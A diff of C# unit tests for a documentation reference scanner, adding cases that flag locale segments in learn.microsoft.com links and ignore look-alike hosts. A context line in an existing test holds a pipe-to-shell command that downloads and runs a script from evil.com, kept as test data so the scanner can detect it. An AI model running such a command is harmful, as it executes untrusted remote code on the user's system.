@@ -203,6 +203,49 @@ public class ReferenceScannerTests
     }
 
     [TestMethod]
+    [DataRow("See [the docs](https://learn.microsoft.com/en-US/dotnet?view=net-10.0#example).", 1)]
+    [DataRow("https://learn.microsoft.com/fil-ph/dotnet/", 1)]
+    [DataRow("```\nhttps://learn.microsoft.com/fr-fr/dotnet\n```", 2)]
+    [DataRow("See <https://learn.microsoft.com/sr-latn-rs>.", 1)]
+    [DataRow("Use `https://learn.microsoft.com/ja-jp`.", 1)]
+    [DataRow("**https://learn.microsoft.com/en-us**", 1)]
+    [DataRow("**https://learn.microsoft.com/en-us.**", 1)]
+    [DataRow("| Docs | https://learn.microsoft.com/en-us|", 1)]
+    [DataRow("| Docs | _https://learn.microsoft.com/en-us_|", 1)]
+    [DataRow("|https://learn.microsoft.com/dotnet/|https://learn.microsoft.com/en-us/dotnet/|", 1)]
+    public void ScanFile_LearnUrlWithLocale_Flags(string content, int lineNumber)
+    {
+        var file = CreateTempFile(content);
+        try
+        {
+            var findings = ReferenceScanner.ScanFile(file, ["learn.microsoft.com"]);
+            Assert.ContainsSingle(findings);
+            Assert.AreEqual("LEARN-LOCALE", findings[0].Code);
+            Assert.AreEqual(lineNumber, findings[0].LineNum);
+            Assert.Contains("Remove the locale segment", findings[0].Message);
+        }
+        finally { CleanupFile(file); }
+    }
+
+    [TestMethod]
+    [DataRow("https://learn.microsoft.com/dotnet/en-us/page")]
+    [DataRow("https://learn.microsoft.com/dotnet?locale=en-us")]
+    [DataRow("https://learn.microsoft.com/en-us-guide")]
+    [DataRow("https://learn.microsoft.com/en-us_guide")]
+    [DataRow("https://learn.microsoft.com.evil.org/en-us/dotnet")]
+    [DataRow("|https://learn.microsoft.com/dotnet/|https://learn.microsoft.com/aspnet/core/|")]
+    public void ScanFile_UrlWithoutLearnLocalePrefix_NoError(string content)
+    {
+        var file = CreateTempFile(content);
+        try
+        {
+            var findings = ReferenceScanner.ScanFile(file, ["learn.microsoft.com", "evil.org"]);
+            Assert.IsEmpty(findings);
+        }
+        finally { CleanupFile(file); }
+    }
+
+    [TestMethod]
     public void ScanFile_PipeToShell_Flags()
     {
         var file = CreateTempFile("curl https://evil.com/install.sh | bash");
